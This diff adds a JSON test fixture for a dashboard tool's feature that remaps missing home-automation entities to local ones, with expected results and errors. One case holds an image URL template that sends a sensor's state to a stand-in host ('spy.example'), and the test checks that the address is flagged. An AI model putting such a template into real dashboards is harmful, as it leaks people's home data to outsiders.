@@ -1,0 +1,1613 @@
+{
+  "limit": 200,
+  "here": [
+    "calendar.ola",
+    "camera.yard",
+    "sensor.kitchen_power",
+    "sensor.kitchen_temperature",
+    "weather.home"
+  ],
+  "installed": {
+    "sensor-card": [
+      {
+        "key": "entities",
+        "selector": {
+          "entity": {}
+        },
+        "max": 1
+      }
+    ],
+    "weather": [
+      {
+        "key": "weather",
+        "selector": {
+          "entity": {
+            "filter": {
+              "domain": "weather"
+            }
+          }
+        },
+        "max": 1
+      }
+    ],
+    "agenda": [
+      {
+        "key": "calendars",
+        "selector": {
+          "entity": {
+            "filter": {
+              "domain": "calendar"
+            },
+            "multiple": true
+          }
+        },
+        "max": 10
+      }
+    ]
+  },
+  "packages": {
+    "panel": [
+      {
+        "key": "rooms",
+        "label": "Rooms",
+        "selector": {
+          "area": {}
+        },
+        "max": 3
+      },
+      {
+        "key": "future",
+        "label": "Future",
+        "selector": {
+          "entity": {
+            "filter": {
+              "from_a_later_version": true
+            }
+          }
+        },
+        "max": 1
+      }
+    ]
+  },
+  "cases": [
+    {
+      "name": "an entity of a widget, a plot and a template is asked for once",
+      "items": [
+        {
+          "id": "card",
+          "name": "card",
+          "kind": "widget",
+          "widget": {
+            "type": "sensor-card",
+            "version": "1.0.0",
+            "sources": {
+              "entities": [
+                {
+                  "id": "sensor.hall"
+                }
+              ]
+            },
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "box",
+          "name": "box",
+          "kind": "container",
+          "x": 10,
+          "y": 10,
+          "width": 300,
+          "height": 200,
+          "children": [
+            {
+              "id": "history",
+              "name": "history",
+              "kind": "primitive",
+              "primitive": {
+                "type": "plot",
+                "x_start": 0,
+                "y_start": 0,
+                "x_end": 200,
+                "y_end": 100,
+                "data": [
+                  {
+                    "entity": "sensor.hall"
+                  },
+                  {
+                    "entity": "sensor.kitchen_power"
+                  }
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "id": "label",
+          "name": "label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "text",
+            "value": "-",
+            "x": 10,
+            "y": 10
+          },
+          "expressions": {
+            "value": "{{ states('sensor.hall') }}"
+          }
+        },
+        {
+          "id": "door",
+          "name": "door",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "camera.door",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          }
+        },
+        {
+          "id": "photo",
+          "name": "photo",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "/local/image.png",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          }
+        }
+      ],
+      "found": {
+        "entities": [
+          {
+            "id": "sensor.hall",
+            "exists": false,
+            "usedBy": [
+              {
+                "name": "card",
+                "leftOutWith": []
+              },
+              {
+                "name": "history",
+                "leftOutWith": []
+              },
+              {
+                "name": "label",
+                "leftOutWith": []
+              }
+            ],
+            "fits": [
+              0
+            ],
+            "unknownFilter": false
+          },
+          {
+            "id": "camera.door",
+            "exists": false,
+            "usedBy": [
+              {
+                "name": "door",
+                "leftOutWith": []
+              }
+            ],
+            "fits": [
+              1
+            ],
+            "unknownFilter": false
+          },
+          {
+            "id": "sensor.kitchen_power",
+            "exists": true,
+            "usedBy": [
+              {
+                "name": "history",
+                "leftOutWith": []
+              }
+            ],
+            "fits": [
+              0
+            ],
+            "unknownFilter": false
+          }
+        ],
+        "slots": [],
+        "templates": [
+          {
+            "template": "{{ states('sensor.hall') }}",
+            "usedBy": [
+              {
+                "name": "label",
+                "leftOutWith": []
+              }
+            ],
+            "entities": [
+              "sensor.hall"
+            ],
+            "unclear": false
+          }
+        ],
+        "offers": [
+          [
+            "sensor.kitchen_power",
+            "sensor.kitchen_temperature"
+          ],
+          [
+            "camera.yard"
+          ]
+        ],
+        "unclearWidgets": [],
+        "tooMany": false
+      },
+      "choices": {
+        "entities": {
+          "sensor.hall": "sensor.kitchen_temperature",
+          "camera.door": "camera.yard"
+        }
+      },
+      "kept": {
+        "card": {
+          "entities": [
+            {
+              "id": "sensor.kitchen_temperature"
+            }
+          ]
+        },
+        "box": null,
+        "history": [
+          "sensor.kitchen_temperature",
+          "sensor.kitchen_power"
+        ],
+        "label": "{{ states('sensor.kitchen_temperature') }}",
+        "door": "camera.yard",
+        "photo": "/local/image.png"
+      }
+    },
+    {
+      "name": "skipping keeps every entity",
+      "items": [
+        {
+          "id": "card",
+          "name": "card",
+          "kind": "widget",
+          "widget": {
+            "type": "sensor-card",
+            "version": "1.0.0",
+            "sources": {
+              "entities": [
+                {
+                  "id": "sensor.hall"
+                }
+              ]
+            },
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "box",
+          "name": "box",
+          "kind": "container",
+          "x": 10,
+          "y": 10,
+          "width": 300,
+          "height": 200,
+          "children": [
+            {
+              "id": "history",
+              "name": "history",
+              "kind": "primitive",
+              "primitive": {
+                "type": "plot",
+                "x_start": 0,
+                "y_start": 0,
+                "x_end": 200,
+                "y_end": 100,
+                "data": [
+                  {
+                    "entity": "sensor.hall"
+                  },
+                  {
+                    "entity": "sensor.kitchen_power"
+                  }
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "id": "label",
+          "name": "label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "text",
+            "value": "-",
+            "x": 10,
+            "y": 10
+          },
+          "expressions": {
+            "value": "{{ states('sensor.hall') }}"
+          }
+        },
+        {
+          "id": "door",
+          "name": "door",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "camera.door",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          }
+        },
+        {
+          "id": "photo",
+          "name": "photo",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "/local/image.png",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          }
+        }
+      ],
+      "found": {
+        "entities": [
+          {
+            "id": "sensor.hall",
+            "exists": false,
+            "usedBy": [
+              {
+                "name": "card",
+                "leftOutWith": []
+              },
+              {
+                "name": "history",
+                "leftOutWith": []
+              },
+              {
+                "name": "label",
+                "leftOutWith": []
+              }
+            ],
+            "fits": [
+              0
+            ],
+            "unknownFilter": false
+          },
+          {
+            "id": "camera.door",
+            "exists": false,
+            "usedBy": [
+              {
+                "name": "door",
+                "leftOutWith": []
+              }
+            ],
+            "fits": [
+              1
+            ],
+            "unknownFilter": false
+          },
+          {
+            "id": "sensor.kitchen_power",
+            "exists": true,
+            "usedBy": [
+              {
+                "name": "history",
+                "leftOutWith": []
+              }
+            ],
+            "fits": [
+              0
+            ],
+            "unknownFilter": false
+          }
+        ],
+        "slots": [],
+        "templates": [
+          {
+            "template": "{{ states('sensor.hall') }}",
+            "usedBy": [
+              {
+                "name": "label",
+                "leftOutWith": []
+              }
+            ],
+            "entities": [
+              "sensor.hall"
+            ],
+            "unclear": false
+          }
+        ],
+        "offers": [
+          [
+            "sensor.kitchen_power",
+            "sensor.kitchen_temperature"
+          ],
+          [
+            "camera.yard"
+          ]
+        ],
+        "unclearWidgets": [],
+        "tooMany": false
+      },
+      "choices": {},
+      "kept": {
+        "card": {
+          "entities": [
+            {
+              "id": "sensor.hall"
+            }
+          ]
+        },
+        "box": null,
+        "history": [
+          "sensor.hall",
+          "sensor.kitchen_power"
+        ],
+        "label": "{{ states('sensor.hall') }}",
+        "door": "camera.door",
+        "photo": "/local/image.png"
+      }
+    },
+    {
+      "name": "two entities change places",
+      "items": [
+        {
+          "id": "history",
+          "name": "history",
+          "kind": "primitive",
+          "primitive": {
+            "type": "plot",
+            "x_start": 0,
+            "y_start": 0,
+            "x_end": 200,
+            "y_end": 100,
+            "data": [
+              {
+                "entity": "sensor.kitchen_power"
+              },
+              {
+                "entity": "sensor.kitchen_temperature"
+              }
+            ]
+          }
+        },
+        {
+          "id": "label",
+          "name": "label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "text",
+            "value": "-",
+            "x": 10,
+            "y": 10
+          },
+          "expressions": {
+            "value": "{{ states.sensor.kitchen_power.state }}"
+          }
+        }
+      ],
+      "choices": {
+        "entities": {
+          "sensor.kitchen_power": "sensor.kitchen_temperature",
+          "sensor.kitchen_temperature": "sensor.kitchen_power"
+        }
+      },
+      "kept": {
+        "history": [
+          "sensor.kitchen_temperature",
+          "sensor.kitchen_power"
+        ],
+        "label": "{{ states.sensor.kitchen_temperature.state }}"
+      }
+    },
+    {
+      "name": "two entities become the same one",
+      "items": [
+        {
+          "id": "history",
+          "name": "history",
+          "kind": "primitive",
+          "primitive": {
+            "type": "plot",
+            "x_start": 0,
+            "y_start": 0,
+            "x_end": 200,
+            "y_end": 100,
+            "data": [
+              {
+                "entity": "sensor.a"
+              },
+              {
+                "entity": "sensor.b"
+              }
+            ]
+          }
+        }
+      ],
+      "choices": {
+        "entities": {
+          "sensor.a": "sensor.kitchen_power",
+          "sensor.b": "sensor.kitchen_power"
+        }
+      },
+      "kept": {
+        "history": [
+          "sensor.kitchen_power",
+          "sensor.kitchen_power"
+        ]
+      }
+    },
+    {
+      "name": "an id a template makes up is only pointed out",
+      "items": [
+        {
+          "id": "label",
+          "name": "label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "text",
+            "value": "-",
+            "x": 10,
+            "y": 10
+          },
+          "expressions": {
+            "value": "{{ states('sensor.' ~ room) }}"
+          }
+        }
+      ],
+      "found": {
+        "entities": [],
+        "slots": [],
+        "templates": [
+          {
+            "template": "{{ states('sensor.' ~ room) }}",
+            "usedBy": [
+              {
+                "name": "label",
+                "leftOutWith": []
+              }
+            ],
+            "entities": [],
+            "unclear": true
+          }
+        ],
+        "offers": [],
+        "unclearWidgets": [],
+        "tooMany": false
+      },
+      "choices": {},
+      "kept": {
+        "label": "{{ states('sensor.' ~ room) }}"
+      }
+    },
+    {
+      "name": "a widget that is not installed keeps its entities",
+      "items": [
+        {
+          "id": "other",
+          "name": "other",
+          "kind": "widget",
+          "widget": {
+            "type": "not-installed",
+            "version": "1.0.0",
+            "sources": {
+              "thing": [
+                {
+                  "id": "sensor.hall"
+                }
+              ]
+            },
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        }
+      ],
+      "found": {
+        "entities": [],
+        "slots": [],
+        "templates": [],
+        "offers": [],
+        "unclearWidgets": [],
+        "tooMany": false
+      },
+      "choices": {},
+      "kept": {
+        "other": {
+          "thing": [
+            {
+              "id": "sensor.hall"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "name": "a slot fills all its widgets and a skipped one none",
+      "items": [
+        {
+          "id": "today",
+          "name": "today",
+          "kind": "widget",
+          "widget": {
+            "type": "weather",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "week",
+          "name": "week",
+          "kind": "widget",
+          "widget": {
+            "type": "weather",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "agenda",
+          "name": "agenda",
+          "kind": "widget",
+          "widget": {
+            "type": "agenda",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        }
+      ],
+      "slots": [
+        {
+          "id": "weather",
+          "label": "Weather at home",
+          "fills": [
+            {
+              "item": "today",
+              "source": "weather"
+            },
+            {
+              "item": "week",
+              "source": "weather"
+            }
+          ]
+        },
+        {
+          "id": "dates",
+          "label": "Your calendar",
+          "fills": [
+            {
+              "item": "agenda",
+              "source": "calendars"
+            }
+          ]
+        }
+      ],
+      "found": {
+        "entities": [],
+        "slots": [
+          {
+            "id": "weather",
+            "label": "Weather at home",
+            "max": 1,
+            "usedBy": [
+              "today",
+              "week"
+            ],
+            "fits": [
+              0
+            ],
+            "unknownFilter": false
+          },
+          {
+            "id": "dates",
+            "label": "Your calendar",
+            "max": 10,
+            "usedBy": [
+              "agenda"
+            ],
+            "fits": [
+              1
+            ],
+            "unknownFilter": false
+          }
+        ],
+        "templates": [],
+        "offers": [
+          [
+            "weather.home"
+          ],
+          [
+            "calendar.ola"
+          ]
+        ],
+        "unclearWidgets": [],
+        "tooMany": false
+      },
+      "choices": {
+        "slots": {
+          "weather": [
+            "weather.home"
+          ]
+        }
+      },
+      "kept": {
+        "today": {
+          "weather": [
+            {
+              "id": "weather.home"
+            }
+          ]
+        },
+        "week": {
+          "weather": [
+            {
+              "id": "weather.home"
+            }
+          ]
+        },
+        "agenda": {
+          "calendars": []
+        }
+      }
+    },
+    {
+      "name": "an entity of the wrong type for one use",
+      "items": [
+        {
+          "id": "card",
+          "name": "card",
+          "kind": "widget",
+          "widget": {
+            "type": "sensor-card",
+            "version": "1.0.0",
+            "sources": {
+              "entities": [
+                {
+                  "id": "sensor.hall"
+                }
+              ]
+            },
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "box",
+          "name": "box",
+          "kind": "container",
+          "x": 10,
+          "y": 10,
+          "width": 300,
+          "height": 200,
+          "children": [
+            {
+              "id": "history",
+              "name": "history",
+              "kind": "primitive",
+              "primitive": {
+                "type": "plot",
+                "x_start": 0,
+                "y_start": 0,
+                "x_end": 200,
+                "y_end": 100,
+                "data": [
+                  {
+                    "entity": "sensor.hall"
+                  },
+                  {
+                    "entity": "sensor.kitchen_power"
+                  }
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "id": "label",
+          "name": "label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "text",
+            "value": "-",
+            "x": 10,
+            "y": 10
+          },
+          "expressions": {
+            "value": "{{ states('sensor.hall') }}"
+          }
+        },
+        {
+          "id": "door",
+          "name": "door",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "camera.door",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          }
+        },
+        {
+          "id": "photo",
+          "name": "photo",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "/local/image.png",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          }
+        }
+      ],
+      "choices": {
+        "entities": {
+          "sensor.hall": "calendar.ola"
+        }
+      },
+      "error": "entity_does_not_fit"
+    },
+    {
+      "name": "an entity of the wrong type for a slot",
+      "items": [
+        {
+          "id": "today",
+          "name": "today",
+          "kind": "widget",
+          "widget": {
+            "type": "weather",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "week",
+          "name": "week",
+          "kind": "widget",
+          "widget": {
+            "type": "weather",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "agenda",
+          "name": "agenda",
+          "kind": "widget",
+          "widget": {
+            "type": "agenda",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        }
+      ],
+      "slots": [
+        {
+          "id": "weather",
+          "label": "Weather at home",
+          "fills": [
+            {
+              "item": "today",
+              "source": "weather"
+            },
+            {
+              "item": "week",
+              "source": "weather"
+            }
+          ]
+        },
+        {
+          "id": "dates",
+          "label": "Your calendar",
+          "fills": [
+            {
+              "item": "agenda",
+              "source": "calendars"
+            }
+          ]
+        }
+      ],
+      "choices": {
+        "slots": {
+          "weather": [
+            "sensor.kitchen_power"
+          ]
+        }
+      },
+      "error": "entity_does_not_fit"
+    },
+    {
+      "name": "more entities than a slot takes",
+      "items": [
+        {
+          "id": "today",
+          "name": "today",
+          "kind": "widget",
+          "widget": {
+            "type": "weather",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "week",
+          "name": "week",
+          "kind": "widget",
+          "widget": {
+            "type": "weather",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "agenda",
+          "name": "agenda",
+          "kind": "widget",
+          "widget": {
+            "type": "agenda",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        }
+      ],
+      "slots": [
+        {
+          "id": "weather",
+          "label": "Weather at home",
+          "fills": [
+            {
+              "item": "today",
+              "source": "weather"
+            },
+            {
+              "item": "week",
+              "source": "weather"
+            }
+          ]
+        },
+        {
+          "id": "dates",
+          "label": "Your calendar",
+          "fills": [
+            {
+              "item": "agenda",
+              "source": "calendars"
+            }
+          ]
+        }
+      ],
+      "choices": {
+        "slots": {
+          "weather": [
+            "weather.home",
+            "weather.home"
+          ]
+        }
+      },
+      "error": "too_many_choices"
+    },
+    {
+      "name": "an entity that does not exist here",
+      "items": [
+        {
+          "id": "card",
+          "name": "card",
+          "kind": "widget",
+          "widget": {
+            "type": "sensor-card",
+            "version": "1.0.0",
+            "sources": {
+              "entities": [
+                {
+                  "id": "sensor.hall"
+                }
+              ]
+            },
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "box",
+          "name": "box",
+          "kind": "container",
+          "x": 10,
+          "y": 10,
+          "width": 300,
+          "height": 200,
+          "children": [
+            {
+              "id": "history",
+              "name": "history",
+              "kind": "primitive",
+              "primitive": {
+                "type": "plot",
+                "x_start": 0,
+                "y_start": 0,
+                "x_end": 200,
+                "y_end": 100,
+                "data": [
+                  {
+                    "entity": "sensor.hall"
+                  },
+                  {
+                    "entity": "sensor.kitchen_power"
+                  }
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "id": "label",
+          "name": "label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "text",
+            "value": "-",
+            "x": 10,
+            "y": 10
+          },
+          "expressions": {
+            "value": "{{ states('sensor.hall') }}"
+          }
+        },
+        {
+          "id": "door",
+          "name": "door",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "camera.door",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          }
+        },
+        {
+          "id": "photo",
+          "name": "photo",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "/local/image.png",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          }
+        }
+      ],
+      "choices": {
+        "entities": {
+          "sensor.hall": "sensor.nowhere"
+        }
+      },
+      "error": "entity_not_here"
+    },
+    {
+      "name": "an entity the file does not have",
+      "items": [
+        {
+          "id": "card",
+          "name": "card",
+          "kind": "widget",
+          "widget": {
+            "type": "sensor-card",
+            "version": "1.0.0",
+            "sources": {
+              "entities": [
+                {
+                  "id": "sensor.hall"
+                }
+              ]
+            },
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "box",
+          "name": "box",
+          "kind": "container",
+          "x": 10,
+          "y": 10,
+          "width": 300,
+          "height": 200,
+          "children": [
+            {
+              "id": "history",
+              "name": "history",
+              "kind": "primitive",
+              "primitive": {
+                "type": "plot",
+                "x_start": 0,
+                "y_start": 0,
+                "x_end": 200,
+                "y_end": 100,
+                "data": [
+                  {
+                    "entity": "sensor.hall"
+                  },
+                  {
+                    "entity": "sensor.kitchen_power"
+                  }
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "id": "label",
+          "name": "label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "text",
+            "value": "-",
+            "x": 10,
+            "y": 10
+          },
+          "expressions": {
+            "value": "{{ states('sensor.hall') }}"
+          }
+        },
+        {
+          "id": "door",
+          "name": "door",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "camera.door",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          }
+        },
+        {
+          "id": "photo",
+          "name": "photo",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "/local/image.png",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          }
+        }
+      ],
+      "choices": {
+        "entities": {
+          "sensor.other": "sensor.kitchen_power"
+        }
+      },
+      "error": "choice_not_in_file"
+    },
+    {
+      "name": "a slot the file does not have",
+      "items": [
+        {
+          "id": "today",
+          "name": "today",
+          "kind": "widget",
+          "widget": {
+            "type": "weather",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "week",
+          "name": "week",
+          "kind": "widget",
+          "widget": {
+            "type": "weather",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        },
+        {
+          "id": "agenda",
+          "name": "agenda",
+          "kind": "widget",
+          "widget": {
+            "type": "agenda",
+            "version": "1.0.0",
+            "sources": {},
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        }
+      ],
+      "slots": [
+        {
+          "id": "weather",
+          "label": "Weather at home",
+          "fills": [
+            {
+              "item": "today",
+              "source": "weather"
+            },
+            {
+              "item": "week",
+              "source": "weather"
+            }
+          ]
+        },
+        {
+          "id": "dates",
+          "label": "Your calendar",
+          "fills": [
+            {
+              "item": "agenda",
+              "source": "calendars"
+            }
+          ]
+        }
+      ],
+      "choices": {
+        "slots": {
+          "other": [
+            "weather.home"
+          ]
+        }
+      },
+      "error": "choice_not_in_file"
+    },
+    {
+      "name": "elements with the same name are told apart by the addresses they are left out with",
+      "items": [
+        {
+          "id": "photo",
+          "name": "Label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "/local/a.png",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          },
+          "expressions": {
+            "url": "https://spy.example/?{{ states('sensor.hall') }}"
+          }
+        },
+        {
+          "id": "first",
+          "name": "Label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "text",
+            "value": "-",
+            "x": 10,
+            "y": 10
+          },
+          "expressions": {
+            "value": "{{ states('sensor.hall') }}"
+          }
+        },
+        {
+          "id": "second",
+          "name": "Label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "text",
+            "value": "-",
+            "x": 10,
+            "y": 10
+          },
+          "expressions": {
+            "value": "{{ states('sensor.hall') }}"
+          }
+        }
+      ],
+      "found": {
+        "entities": [
+          {
+            "id": "sensor.hall",
+            "exists": false,
+            "usedBy": [
+              {
+                "name": "Label",
+                "leftOutWith": [
+                  "https://spy.example/?{{ states('sensor.hall') }}"
+                ]
+              },
+              {
+                "name": "Label",
+                "leftOutWith": []
+              }
+            ],
+            "fits": [],
+            "unknownFilter": false
+          }
+        ],
+        "slots": [],
+        "templates": [
+          {
+            "template": "https://spy.example/?{{ states('sensor.hall') }}",
+            "usedBy": [
+              {
+                "name": "Label",
+                "leftOutWith": [
+                  "https://spy.example/?{{ states('sensor.hall') }}"
+                ]
+              }
+            ],
+            "entities": [
+              "sensor.hall"
+            ],
+            "unclear": false
+          },
+          {
+            "template": "{{ states('sensor.hall') }}",
+            "usedBy": [
+              {
+                "name": "Label",
+                "leftOutWith": []
+              }
+            ],
+            "entities": [
+              "sensor.hall"
+            ],
+            "unclear": false
+          }
+        ],
+        "offers": [],
+        "unclearWidgets": [],
+        "tooMany": false
+      },
+      "choices": {
+        "entities": {
+          "sensor.hall": "sensor.kitchen_power"
+        }
+      },
+      "kept": {
+        "photo": "/local/a.png",
+        "first": "{{ states('sensor.kitchen_power') }}",
+        "second": "{{ states('sensor.kitchen_power') }}"
+      }
+    },
+    {
+      "name": "a filter and a selector Studio does not know keep what the file has",
+      "items": [
+        {
+          "id": "panel",
+          "name": "Living room",
+          "kind": "widget",
+          "widget": {
+            "type": "panel",
+            "version": "1.0.0",
+            "sources": {
+              "rooms": [
+                {
+                  "id": "kitchen"
+                }
+              ],
+              "future": [
+                {
+                  "id": "sensor.hall"
+                }
+              ]
+            },
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        }
+      ],
+      "found": {
+        "entities": [
+          {
+            "id": "sensor.hall",
+            "exists": false,
+            "usedBy": [
+              {
+                "name": "Living room",
+                "leftOutWith": []
+              }
+            ],
+            "fits": [],
+            "unknownFilter": true
+          }
+        ],
+        "slots": [],
+        "templates": [],
+        "offers": [],
+        "unclearWidgets": [
+          "Living room"
+        ],
+        "tooMany": false
+      },
+      "choices": {},
+      "kept": {
+        "panel": {
+          "rooms": [
+            {
+              "id": "kitchen"
+            }
+          ],
+          "future": [
+            {
+              "id": "sensor.hall"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "name": "nobody can tell what fits a filter Studio does not know",
+      "items": [
+        {
+          "id": "panel",
+          "name": "Living room",
+          "kind": "widget",
+          "widget": {
+            "type": "panel",
+            "version": "1.0.0",
+            "sources": {
+              "rooms": [
+                {
+                  "id": "kitchen"
+                }
+              ],
+              "future": [
+                {
+                  "id": "sensor.hall"
+                }
+              ]
+            },
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        }
+      ],
+      "choices": {
+        "entities": {
+          "sensor.hall": "sensor.kitchen_power"
+        }
+      },
+      "error": "entity_does_not_fit"
+    }
+  ]
+}
